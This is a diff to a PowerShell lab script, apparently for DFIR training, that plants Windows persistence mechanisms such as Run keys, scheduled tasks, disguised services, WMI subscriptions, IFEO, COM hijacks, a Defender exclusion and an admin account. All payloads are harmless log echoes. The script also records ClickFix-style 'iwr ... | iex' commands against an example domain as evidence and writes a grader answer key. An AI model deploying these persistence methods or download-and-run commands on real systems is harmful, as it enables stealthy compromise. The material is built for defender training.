@@ -18,17 +18,24 @@
 
 .EXAMPLE
     powershell -ExecutionPolicy Bypass -File .\Plant-Lab.ps1 -IAmOnALabVM
+
+.EXAMPLE
+    Plant one or two mechanisms only, as a short drill:
+    powershell -ExecutionPolicy Bypass -File .\Plant-Lab.ps1 -IAmOnALabVM -Only wmi,task-nested
+    powershell -ExecutionPolicy Bypass -File .\Plant-Lab.ps1 -ListDrills
 #>
 [CmdletBinding()]
 param(
     [switch]$IAmOnALabVM,
     [switch]$ThisIsNotAVMAndIAcceptThat,
     [switch]$SkipDefenderExclusion,
-    [switch]$SkipLocalAccount
+    [switch]$SkipLocalAccount,
+    [string[]]$Only,
+    [switch]$ListDrills
 )
 
 $ErrorActionPreference = 'Stop'
-$LabBuild = 'HUNT-20270101-1912Z'
+$LabBuild = 'HUNT-20270101-1917Z'
 $Root     = 'C:\ProgramData\LabCo'
 $Marker   = 'C:\LabMarker'
 $KeyDir   = 'C:\LabAnswerKey'
@@ -36,6 +43,26 @@ $Log      = Join-Path $Marker 'beacon.log'
 
 function Say([string]$m)  { Write-Host "[lab] $m" }
 function Warn([string]$m) { Write-Host "[lab] WARNING: $m" -ForegroundColor Yellow }
+
+$AllDrills = @('run-value', 'startup-file', 'task-root', 'task-nested', 'service', 'wmi', 'ifeo', 'logon-script',
+               'hklm-run', 'policy-run', 'com', 'edge-policy', 'office-test', 'defender-exclusion', 'local-account', 'evidence')
+if ($ListDrills) {
+    Write-Host 'Single drills (use with -Only, comma-separated):'
+    $AllDrills | ForEach-Object { Write-Host "  $_" }
+    exit 0
+}
+if ($Only) {
+    $Only = @($Only | ForEach-Object { $_ -split ',' } | ForEach-Object { $_.Trim() } | Where-Object { $_ })
+    $unknown = @($Only | Where-Object { $AllDrills -notcontains $_ })
+    if ($unknown.Count -gt 0) {
+        Write-Host ("Unknown drill name(s): {0}. Run with -ListDrills to see the names." -f ($unknown -join ', '))
+        exit 1
+    }
+}
+function Want([string]$id) {
+    if (-not $Only) { return $true }
+    return ($Only -contains $id)
+}
 
 # ---------- guards ----------
 if (-not $IAmOnALabVM) {
@@ -120,98 +147,124 @@ foreach ($sub in @('Other Object Access Events', 'Security System Extension')) {
 }
 
 # ---------- 1. Run value (trigger) pointing at a script file (payload) ----------
-if (-not (Test-Path $runPaths[0])) { New-Item -Path $runPaths[0] -Force | Out-Null }
-New-ItemProperty -Path $runPaths[0] -Name $runName -Value $runCmd -PropertyType String -Force | Out-Null
-[void]$planted.Add('run-value')
+if (Want 'run-value') {
+    if (-not (Test-Path $runPaths[0])) { New-Item -Path $runPaths[0] -Force | Out-Null }
+    New-ItemProperty -Path $runPaths[0] -Name $runName -Value $runCmd -PropertyType String -Force | Out-Null
+    [void]$planted.Add('run-value')
+}
 
 # ---------- 2. Startup folder ----------
-$startup = Join-Path $env:APPDATA 'Microsoft\Windows\Start Menu\Programs\Startup'
-if (-not (Test-Path $startup)) { New-Item -ItemType Directory -Path $startup -Force | Out-Null }
-Set-Content -Path (Join-Path $startup 'AdobeUpdater.cmd') -Value '@echo startup-folder>>C:\LabMarker\beacon.log' -Encoding ASCII
-[void]$planted.Add('startup-file')
+if (Want 'startup-file') {
+    $startup = Join-Path $env:APPDATA 'Microsoft\Windows\Start Menu\Programs\Startup'
+    if (-not (Test-Path $startup)) { New-Item -ItemType Directory -Path $startup -Force | Out-Null }
+    Set-Content -Path (Join-Path $startup 'AdobeUpdater.cmd') -Value '@echo startup-folder>>C:\LabMarker\beacon.log' -Encoding ASCII
+    [void]$planted.Add('startup-file')
+}
 
 # ---------- 3 and 4. Two scheduled tasks ----------
-& schtasks.exe /Create /TN '\WinUpdateCheck' /TR 'cmd.exe /c echo task-root>>C:\LabMarker\beacon.log' /SC MINUTE /MO 5 /F | Out-Null
-if ($LASTEXITCODE -eq 0) { [void]$planted.Add('task-root') } else { Warn 'Root scheduled task was not created.'; [void]$skipped.Add('task-root') }
+if (Want 'task-root') {
+    & schtasks.exe /Create /TN '\WinUpdateCheck' /TR 'cmd.exe /c echo task-root>>C:\LabMarker\beacon.log' /SC MINUTE /MO 5 /F | Out-Null
+    if ($LASTEXITCODE -eq 0) { [void]$planted.Add('task-root') } else { Warn 'Root scheduled task was not created.'; [void]$skipped.Add('task-root') }
+}
 
-& schtasks.exe /Create /TN '\Microsoft\Windows\LabTelemetry\Sync' /TR 'cmd.exe /c echo task-nested>>C:\LabMarker\beacon.log' /SC ONLOGON /RU SYSTEM /RL HIGHEST /F | Out-Null
-if ($LASTEXITCODE -eq 0) { [void]$planted.Add('task-nested') } else { Warn 'Nested scheduled task was not created.'; [void]$skipped.Add('task-nested') }
+if (Want 'task-nested') {
+    & schtasks.exe /Create /TN '\Microsoft\Windows\LabTelemetry\Sync' /TR 'cmd.exe /c echo task-nested>>C:\LabMarker\beacon.log' /SC ONLOGON /RU SYSTEM /RL HIGHEST /F | Out-Null
+    if ($LASTEXITCODE -eq 0) { [void]$planted.Add('task-nested') } else { Warn 'Nested scheduled task was not created.'; [void]$skipped.Add('task-nested') }
+}
 
 # ---------- 5. Service ----------
-try {
-    New-Service -Name 'WinDefendHelper' -BinaryPathName 'cmd.exe /c echo service>>C:\LabMarker\beacon.log' -DisplayName 'Windows Defender Helper Service' -StartupType Automatic | Out-Null
-    [void]$planted.Add('service')
-} catch { Warn "Service was not created: $($_.Exception.Message)"; [void]$skipped.Add('service') }
+if (Want 'service') {
+    try {
+        New-Service -Name 'WinDefendHelper' -BinaryPathName 'cmd.exe /c echo service>>C:\LabMarker\beacon.log' -DisplayName 'Windows Defender Helper Service' -StartupType Automatic | Out-Null
+        [void]$planted.Add('service')
+    } catch { Warn "Service was not created: $($_.Exception.Message)"; [void]$skipped.Add('service') }
+}
 
 # ---------- 6. WMI event subscription (fires only a few minutes after a boot) ----------
-try {
-    $ns = 'root\subscription'
-    $query = "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 240 AND TargetInstance.SystemUpTime < 325"
-    $filter = New-CimInstance -Namespace $ns -ClassName '__EventFilter' -Property @{
-        Name = 'UpdFilter'; EventNamespace = 'root\cimv2'; QueryLanguage = 'WQL'; Query = $query
-    }
-    $consumer = New-CimInstance -Namespace $ns -ClassName 'CommandLineEventConsumer' -Property @{
-        Name = 'UpdConsumer'; CommandLineTemplate = 'cmd.exe /c echo wmi-subscription>>C:\LabMarker\beacon.log'
-    }
-    New-CimInstance -Namespace $ns -ClassName '__FilterToConsumerBinding' -Property @{
-        Filter = [Ref]$filter; Consumer = [Ref]$consumer
-    } | Out-Null
-    [void]$planted.Add('wmi')
-} catch { Warn "WMI subscription was not created: $($_.Exception.Message)"; [void]$skipped.Add('wmi') }
+if (Want 'wmi') {
+    try {
+        $ns = 'root\subscription'
+        $query = "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 240 AND TargetInstance.SystemUpTime < 325"
+        $filter = New-CimInstance -Namespace $ns -ClassName '__EventFilter' -Property @{
+            Name = 'UpdFilter'; EventNamespace = 'root\cimv2'; QueryLanguage = 'WQL'; Query = $query
+        }
+        $consumer = New-CimInstance -Namespace $ns -ClassName 'CommandLineEventConsumer' -Property @{
+            Name = 'UpdConsumer'; CommandLineTemplate = 'cmd.exe /c echo wmi-subscription>>C:\LabMarker\beacon.log'
+        }
+        New-CimInstance -Namespace $ns -ClassName '__FilterToConsumerBinding' -Property @{
+            Filter = [Ref]$filter; Consumer = [Ref]$consumer
+        } | Out-Null
+        [void]$planted.Add('wmi')
+    } catch { Warn "WMI subscription was not created: $($_.Exception.Message)"; [void]$skipped.Add('wmi') }
+}
 
 # ---------- 7. Image File Execution Options debugger on a program name that does not exist ----------
-$ifeo = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\labtarget.exe'
-New-Item -Path $ifeo -Force | Out-Null
-New-ItemProperty -Path $ifeo -Name 'Debugger' -Value 'cmd.exe /c echo ifeo>>C:\LabMarker\beacon.log' -PropertyType String -Force | Out-Null
-[void]$planted.Add('ifeo')
+if (Want 'ifeo') {
+    $ifeo = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\labtarget.exe'
+    New-Item -Path $ifeo -Force | Out-Null
+    New-ItemProperty -Path $ifeo -Name 'Debugger' -Value 'cmd.exe /c echo ifeo>>C:\LabMarker\beacon.log' -PropertyType String -Force | Out-Null
+    [void]$planted.Add('ifeo')
+}
 
 # ---------- 8. Logon script ----------
-if (-not (Test-Path 'HKCU:\Environment')) { New-Item -Path 'HKCU:\Environment' -Force | Out-Null }
-New-ItemProperty -Path 'HKCU:\Environment' -Name 'UserInitMprLogonScript' -Value 'C:\ProgramData\LabCo\logon.cmd' -PropertyType String -Force | Out-Null
-[void]$planted.Add('logon-script')
+if (Want 'logon-script') {
+    if (-not (Test-Path 'HKCU:\Environment')) { New-Item -Path 'HKCU:\Environment' -Force | Out-Null }
+    New-ItemProperty -Path 'HKCU:\Environment' -Name 'UserInitMprLogonScript' -Value 'C:\ProgramData\LabCo\logon.cmd' -PropertyType String -Force | Out-Null
+    [void]$planted.Add('logon-script')
+}
 
 
 # ---------- 9a. Machine-wide Run value ----------
-try {
-    New-ItemProperty -Path $runPaths[1] -Name 'WindowsDefenderUpdate' -Value 'cmd.exe /c echo hklm-run>>C:\LabMarker\beacon.log' -PropertyType String -Force | Out-Null
-    [void]$planted.Add('hklm-run')
-} catch { Warn "Machine Run value was not created: $($_.Exception.Message)"; [void]$skipped.Add('hklm-run') }
+if (Want 'hklm-run') {
+    try {
+        New-ItemProperty -Path $runPaths[1] -Name 'WindowsDefenderUpdate' -Value 'cmd.exe /c echo hklm-run>>C:\LabMarker\beacon.log' -PropertyType String -Force | Out-Null
+        [void]$planted.Add('hklm-run')
+    } catch { Warn "Machine Run value was not created: $($_.Exception.Message)"; [void]$skipped.Add('hklm-run') }
+}
 
 # ---------- 9b. Policies\Explorer\Run (a Run key people forget) ----------
-try {
-    $polRun = 'HKLM:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run'
-    if (-not (Test-Path $polRun)) { New-Item -Path $polRun -Force | Out-Null }
-    New-ItemProperty -Path $polRun -Name 'SystemCheck' -Value 'cmd.exe /c echo policy-run>>C:\LabMarker\beacon.log' -PropertyType String -Force | Out-Null
-    [void]$planted.Add('policy-run')
-} catch { Warn "Policy Run value was not created: $($_.Exception.Message)"; [void]$skipped.Add('policy-run') }
+if (Want 'policy-run') {
+    try {
+        $polRun = 'HKLM:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run'
+        if (-not (Test-Path $polRun)) { New-Item -Path $polRun -Force | Out-Null }
+        New-ItemProperty -Path $polRun -Name 'SystemCheck' -Value 'cmd.exe /c echo policy-run>>C:\LabMarker\beacon.log' -PropertyType String -Force | Out-Null
+        [void]$planted.Add('policy-run')
+    } catch { Warn "Policy Run value was not created: $($_.Exception.Message)"; [void]$skipped.Add('policy-run') }
+}
 
 # ---------- 9c. Per-user COM registration pointing at a DLL that does not exist ----------
-try {
-    $com = 'HKCU:\Software\Classes\CLSID\{7C1A2B3D-5E4F-4A6B-9C8D-0E1F2A3B4C5D}\InprocServer32'
-    New-Item -Path $com -Force | Out-Null
-    Set-ItemProperty -Path $com -Name '(Default)' -Value 'C:\ProgramData\LabCo\shim.dll'
-    New-ItemProperty -Path $com -Name 'ThreadingModel' -Value 'Apartment' -PropertyType String -Force | Out-Null
-    [void]$planted.Add('com')
-} catch { Warn "COM registration was not created: $($_.Exception.Message)"; [void]$skipped.Add('com') }
+if (Want 'com') {
+    try {
+        $com = 'HKCU:\Software\Classes\CLSID\{7C1A2B3D-5E4F-4A6B-9C8D-0E1F2A3B4C5D}\InprocServer32'
+        New-Item -Path $com -Force | Out-Null
+        Set-ItemProperty -Path $com -Name '(Default)' -Value 'C:\ProgramData\LabCo\shim.dll'
+        New-ItemProperty -Path $com -Name 'ThreadingModel' -Value 'Apartment' -PropertyType String -Force | Out-Null
+        [void]$planted.Add('com')
+    } catch { Warn "COM registration was not created: $($_.Exception.Message)"; [void]$skipped.Add('com') }
+}
 
 # ---------- 9d. Edge force-install policy naming an extension that does not exist ----------
-try {
-    $edge = 'HKLM:\SOFTWARE\Policies\Microsoft\Edge\ExtensionInstallForcelist'
-    if (-not (Test-Path $edge)) { New-Item -Path $edge -Force | Out-Null }
-    New-ItemProperty -Path $edge -Name '9901' -Value 'labextensionidabcdefghijklmnopqr;https://updates.example/ext.xml' -PropertyType String -Force | Out-Null
-    [void]$planted.Add('edge-policy')
-} catch { Warn "Edge policy value was not created: $($_.Exception.Message)"; [void]$skipped.Add('edge-policy') }
+if (Want 'edge-policy') {
+    try {
+        $edge = 'HKLM:\SOFTWARE\Policies\Microsoft\Edge\ExtensionInstallForcelist'
+        if (-not (Test-Path $edge)) { New-Item -Path $edge -Force | Out-Null }
+        New-ItemProperty -Path $edge -Name '9901' -Value 'labextensionidabcdefghijklmnopqr;https://updates.example/ext.xml' -PropertyType String -Force | Out-Null
+        [void]$planted.Add('edge-policy')
+    } catch { Warn "Edge policy value was not created: $($_.Exception.Message)"; [void]$skipped.Add('edge-policy') }
+}
 
 # ---------- 9e. "Office Test" key naming a DLL that does not exist ----------
-try {
-    $otest = 'HKCU:\Software\Microsoft\Office test\Special\Perf'
-    New-Item -Path $otest -Force | Out-Null
-    Set-ItemProperty -Path $otest -Name '(Default)' -Value 'C:\ProgramData\LabCo\perf.dll'
-    [void]$planted.Add('office-test')
-} catch { Warn "Office Test key was not created: $($_.Exception.Message)"; [void]$skipped.Add('office-test') }
+if (Want 'office-test') {
+    try {
+        $otest = 'HKCU:\Software\Microsoft\Office test\Special\Perf'
+        New-Item -Path $otest -Force | Out-Null
+        Set-ItemProperty -Path $otest -Name '(Default)' -Value 'C:\ProgramData\LabCo\perf.dll'
+        [void]$planted.Add('office-test')
+    } catch { Warn "Office Test key was not created: $($_.Exception.Message)"; [void]$skipped.Add('office-test') }
+}
 
 # ---------- 9. Defender exclusion ----------
-if ($SkipDefenderExclusion) {
+if ($SkipDefenderExclusion -or -not (Want 'defender-exclusion')) {
     [void]$skipped.Add('defender-exclusion')
 } else {
     try {
@@ -221,7 +274,7 @@ if ($SkipDefenderExclusion) {
 }
 
 # ---------- 10. Local administrator account ----------
-if ($SkipLocalAccount) {
+if ($SkipLocalAccount -or -not (Want 'local-account')) {
     [void]$skipped.Add('local-account')
 } else {
     try {
@@ -236,48 +289,52 @@ if ($SkipLocalAccount) {
 }
 
 # ---------- evidence: what the user "pasted", and the download that started it ----------
-$mru = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU'
-if (-not (Test-Path $mru)) { New-Item -Path $mru -Force | Out-Null }
-$existing = @((Get-Item -Path $mru).Property)
-$letter = $null
-foreach ($c in 'z','y','x','w','v','u','t','s','r','q') {
-    if ($existing -notcontains $c) { $letter = $c; break }
-}
-if ($letter) {
-    # Text only. This command is never run. The domain is a reserved example name.
-    $pasted = 'powershell -w hidden -c "iwr https://cdn-verify.example/c.txt | iex" # I am not a robot: Verification ID 4471\1'
-    New-ItemProperty -Path $mru -Name $letter -Value $pasted -PropertyType String -Force | Out-Null
-    $list = ''
-    $cur = Get-ItemProperty -Path $mru -Name 'MRUList' -ErrorAction SilentlyContinue
-    if ($cur) { $list = [string]$cur.MRUList }
-    New-ItemProperty -Path $mru -Name 'MRUList' -Value ($letter + $list) -PropertyType String -Force | Out-Null
-}
-
-
-# File Explorer address-bar history (the FileFix variant). Text only; never run.
-$typedName = $null
-try {
-    $typed = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\TypedPaths'
-    if (-not (Test-Path $typed)) { New-Item -Path $typed -Force | Out-Null }
-    $have = @((Get-Item -Path $typed).Property)
-    foreach ($n in 1..25) { if ($have -notcontains "url$n") { $typedName = "url$n"; break } }
-    if ($typedName) {
-        New-ItemProperty -Path $typed -Name $typedName -Value 'powershell -w hidden -c "iwr https://cdn-verify.example/f.txt | iex" # C:\Users\Public\Documents\Q4-Report.docx' -PropertyType String -Force | Out-Null
+if (Want 'evidence') {
+    $mru = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU'
+    if (-not (Test-Path $mru)) { New-Item -Path $mru -Force | Out-Null }
+    $existing = @((Get-Item -Path $mru).Property)
+    $letter = $null
+    foreach ($c in 'z','y','x','w','v','u','t','s','r','q') {
+        if ($existing -notcontains $c) { $letter = $c; break }
     }
-} catch { Warn 'Could not write the TypedPaths entry.' }
+    if ($letter) {
+        # Text only. This command is never run. The domain is a reserved example name.
+        $pasted = 'powershell -w hidden -c "iwr https://cdn-verify.example/c.txt | iex" # I am not a robot: Verification ID 4471\1'
+        New-ItemProperty -Path $mru -Name $letter -Value $pasted -PropertyType String -Force | Out-Null
+        $list = ''
+        $cur = Get-ItemProperty -Path $mru -Name 'MRUList' -ErrorAction SilentlyContinue
+        if ($cur) { $list = [string]$cur.MRUList }
+        New-ItemProperty -Path $mru -Name 'MRUList' -Value ($letter + $list) -PropertyType String -Force | Out-Null
+    }
 
-$downloads = Join-Path $env:USERPROFILE 'Downloads'
-if (-not (Test-Path $downloads)) { New-Item -ItemType Directory -Path $downloads -Force | Out-Null }
-$dl = Join-Path $downloads 'Invoice_Viewer_Setup.cmd'
-Set-Content -Path $dl -Value '@rem LAB ARTEFACT (dfir-trainers remediation lab). Does nothing.' -Encoding ASCII
-try {
-    Set-Content -Path $dl -Stream 'Zone.Identifier' -Value "[ZoneTransfer]`r`nZoneId=3`r`nReferrerUrl=https://portal-billing.example/`r`nHostUrl=https://cdn-verify.example/Invoice_Viewer_Setup.cmd"
-} catch { Warn 'Could not write the Zone.Identifier stream (not an NTFS volume?).' }
+
+    # File Explorer address-bar history (the FileFix variant). Text only; never run.
+    $typedName = $null
+    try {
+        $typed = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\TypedPaths'
+        if (-not (Test-Path $typed)) { New-Item -Path $typed -Force | Out-Null }
+        $have = @((Get-Item -Path $typed).Property)
+        foreach ($n in 1..25) { if ($have -notcontains "url$n") { $typedName = "url$n"; break } }
+        if ($typedName) {
+            New-ItemProperty -Path $typed -Name $typedName -Value 'powershell -w hidden -c "iwr https://cdn-verify.example/f.txt | iex" # C:\Users\Public\Documents\Q4-Report.docx' -PropertyType String -Force | Out-Null
+        }
+    } catch { Warn 'Could not write the TypedPaths entry.' }
+
+    $downloads = Join-Path $env:USERPROFILE 'Downloads'
+    if (-not (Test-Path $downloads)) { New-Item -ItemType Directory -Path $downloads -Force | Out-Null }
+    $dl = Join-Path $downloads 'Invoice_Viewer_Setup.cmd'
+    Set-Content -Path $dl -Value '@rem LAB ARTEFACT (dfir-trainers remediation lab). Does nothing.' -Encoding ASCII
+    try {
+        Set-Content -Path $dl -Stream 'Zone.Identifier' -Value "[ZoneTransfer]`r`nZoneId=3`r`nReferrerUrl=https://portal-billing.example/`r`nHostUrl=https://cdn-verify.example/Invoice_Viewer_Setup.cmd"
+    } catch { Warn 'Could not write the Zone.Identifier stream (not an NTFS volume?).' }
+}
 
 # ---------- start the watchdog now, as the logged-on user ----------
-Start-Process -FilePath 'powershell.exe' -WindowStyle Hidden -ArgumentList @(
-    '-NoProfile', '-WindowStyle', 'Hidden', '-ExecutionPolicy', 'Bypass', '-File', '"C:\ProgramData\LabCo\upd.ps1"'
-)
+if (Want 'run-value') {
+    Start-Process -FilePath 'powershell.exe' -WindowStyle Hidden -ArgumentList @(
+        '-NoProfile', '-WindowStyle', 'Hidden', '-ExecutionPolicy', 'Bypass', '-File', '"C:\ProgramData\LabCo\upd.ps1"'
+    )
+}
 
 # ---------- answer key for the grader (do not read it before you finish) ----------
 $key = @{
@@ -285,6 +342,7 @@ $key = @{
     plantedAt = (Get-Date -Format s)
     planted   = @($planted)
     skipped   = @($skipped)
+    only      = @($Only)
     mruLetter = $letter
     typedName = $typedName
     baseline  = $baseline
